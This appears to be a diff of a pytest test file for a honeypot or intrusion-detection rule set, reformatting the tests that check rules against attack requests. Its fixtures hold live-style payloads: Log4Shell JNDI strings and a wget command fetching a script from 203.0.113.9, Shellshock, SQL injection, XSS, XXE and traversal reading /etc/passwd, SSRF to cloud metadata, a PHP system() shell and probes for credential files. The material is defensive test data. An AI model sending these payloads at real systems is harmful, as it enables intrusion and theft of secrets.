@@ -4,6 +4,7 @@ from __future__ import annotations
 
 import json
 import os
+import pathlib
 import time
 
 import pytest
@@ -31,45 +32,58 @@ def ids(**kw):
 
 def test_rule_file_follows_its_schema():
     import jsonschema
-    doc = json.load(open(rules.PATH, encoding="utf-8"))
-    schema = json.load(open(os.path.join(ROOT, "schemas", "cygne-rules-1.json"), encoding="utf-8"))
+    doc = json.loads(pathlib.Path(rules.PATH).read_text(encoding="utf-8"))
+    schema = json.loads(pathlib.Path(os.path.join(ROOT, "schemas", "cygne-rules-1.json")).read_text(encoding="utf-8"))
     jsonschema.Draft202012Validator(schema).validate(doc)
 
 
-@pytest.mark.parametrize("rule,kw", [
-    ("HP-0001", dict(headers=[("User-Agent", "${jndi:ldap://203.0.113.9/a}")])),
-    ("HP-0001", dict(query="x=$%7B$%7Blower:j%7Dndi:ldap://203.0.113.9/a%7D")),
-    ("HP-0002", dict(headers=[("User-Agent", "() { :; }; /bin/bash -c id")])),
-    ("HP-0003", dict(path="/cgi-bin/.%2e/.%2e/.%2e/bin/sh")),
-    ("HP-0004", dict(path="/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php")),
-    ("HP-0005", dict(path="/index.php", query="s=/index/\\think\\app/invokefunction&function=call_user_func_array")),
-    ("HP-0006", dict(path="/index.php", query="%ADd+allow_url_include%3d1")),
-    ("HP-0010", dict(path="/tmui/login.jsp/..;/tmui/locallb/workspace/fileRead.jsp")),
-    ("HP-0012", dict(path="/remote/fgt_lang", query="lang=/../../../..//////////dev/cmdb/sslvpn_websession")),
-    ("HP-0014", dict(path="/cgi-bin/luci/;stok=/locale", query="form=country")),
-    ("HP-0100", dict(path="/app/.env")), ("HP-0100", dict(path="/.env.production")),
-    ("HP-0101", dict(path="/.git/config")), ("HP-0102", dict(path="/.aws/credentials")),
-    ("HP-0103", dict(path="/actuator/env")), ("HP-0110", dict(path="/a", query="f=..%2f..%2fetc%2fpasswd")),
-    ("HP-0111", dict(path="/x", query="ip=1;wget%20http://203.0.113.9/a.sh")),
-    ("HP-0112", dict(path="/x", query="id=1'%20or%201=1")), ("HP-0112", dict(path="/x", query="id=1+union+select+1,2")),
-    ("HP-0113", dict(path="/x", query="q=%3Cscript%3Ealert(1)")),
-    ("HP-0114", dict(path="/x", query="url=http://169.254.169.254/latest/meta-data/")),
-    ("HP-0115", dict(method="POST", body=b'<!DOCTYPE a [<!ENTITY x SYSTEM "file:///etc/passwd">]>')),
-    ("HP-0116", dict(method="POST", body=b"<?php system('id');")),
-    ("HP-0120", dict(method="POST", path="/wp-login.php")), ("HP-0121", dict(method="POST", path="/login")),
-    ("HP-0121", dict(path="/admin", headers=[("Authorization", "Basic admin:masked:5:0123456789abcdef")])),
-    ("HP-0130", dict(canary="replayed")), ("HP-0140", dict(route="/{proxy}")), ("HP-0150", dict(path="/api/tags")),
-])
+@pytest.mark.parametrize(
+    "rule,kw",
+    [
+        ("HP-0001", {"headers": [("User-Agent", "${jndi:ldap://203.0.113.9/a}")]}),
+        ("HP-0001", {"query": "x=$%7B$%7Blower:j%7Dndi:ldap://203.0.113.9/a%7D"}),
+        ("HP-0002", {"headers": [("User-Agent", "() { :; }; /bin/bash -c id")]}),
+        ("HP-0003", {"path": "/cgi-bin/.%2e/.%2e/.%2e/bin/sh"}),
+        ("HP-0004", {"path": "/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php"}),
+        (
+            "HP-0005",
+            {"path": "/index.php", "query": "s=/index/\\think\\app/invokefunction&function=call_user_func_array"},
+        ),
+        ("HP-0006", {"path": "/index.php", "query": "%ADd+allow_url_include%3d1"}),
+        ("HP-0010", {"path": "/tmui/login.jsp/..;/tmui/locallb/workspace/fileRead.jsp"}),
+        ("HP-0012", {"path": "/remote/fgt_lang", "query": "lang=/../../../..//////////dev/cmdb/sslvpn_websession"}),
+        ("HP-0014", {"path": "/cgi-bin/luci/;stok=/locale", "query": "form=country"}),
+        ("HP-0100", {"path": "/app/.env"}),
+        ("HP-0100", {"path": "/.env.production"}),
+        ("HP-0101", {"path": "/.git/config"}),
+        ("HP-0102", {"path": "/.aws/credentials"}),
+        ("HP-0103", {"path": "/actuator/env"}),
+        ("HP-0110", {"path": "/a", "query": "f=..%2f..%2fetc%2fpasswd"}),
+        ("HP-0111", {"path": "/x", "query": "ip=1;wget%20http://203.0.113.9/a.sh"}),
+        ("HP-0112", {"path": "/x", "query": "id=1'%20or%201=1"}),
+        ("HP-0112", {"path": "/x", "query": "id=1+union+select+1,2"}),
+        ("HP-0113", {"path": "/x", "query": "q=%3Cscript%3Ealert(1)"}),
+        ("HP-0114", {"path": "/x", "query": "url=http://169.254.169.254/latest/meta-data/"}),
+        ("HP-0115", {"method": "POST", "body": b'<!DOCTYPE a [<!ENTITY x SYSTEM "file:///etc/passwd">]>'}),
+        ("HP-0116", {"method": "POST", "body": b"<?php system('id');"}),
+        ("HP-0120", {"method": "POST", "path": "/wp-login.php"}),
+        ("HP-0121", {"method": "POST", "path": "/login"}),
+        ("HP-0121", {"path": "/admin", "headers": [("Authorization", "Basic admin:masked:5:0123456789abcdef")]}),
+        ("HP-0130", {"canary": "replayed"}),
+        ("HP-0140", {"route": "/{proxy}"}),
+        ("HP-0150", {"path": "/api/tags"}),
+    ],
+)
 def test_rules_match(rule, kw):
     assert rule in ids(**kw)
 
 
 @pytest.mark.parametrize("kw", [
-    dict(path="/"), dict(path="/docs"), dict(path="/pricing", query="plan=team&utm_source=mail"), dict(path="/login"),
-    dict(path="/environment"), dict(path="/shellfish.html"), dict(path="/search", query="q=union+station+select+cafe"),
-    dict(path="/", headers=[("User-Agent", "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko)"),
+    {"path": "/"}, {"path": "/docs"}, {"path": "/pricing", "query": "plan=team&utm_source=mail"}, {"path": "/login"},
+    {"path": "/environment"}, {"path": "/shellfish.html"}, {"path": "/search", "query": "q=union+station+select+cafe"},
+    {"path": "/", "headers": [("User-Agent", "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko)"),
                             ("Accept", "text/html,application/xhtml+xml;q=0.9,*/*;q=0.8"),
-                            ("Cookie", "theme=dark; id=4")]),
+                            ("Cookie", "theme=dark; id=4")]},
 ])
 def test_ordinary_requests_match_nothing(kw):
     assert ids(**kw) == []
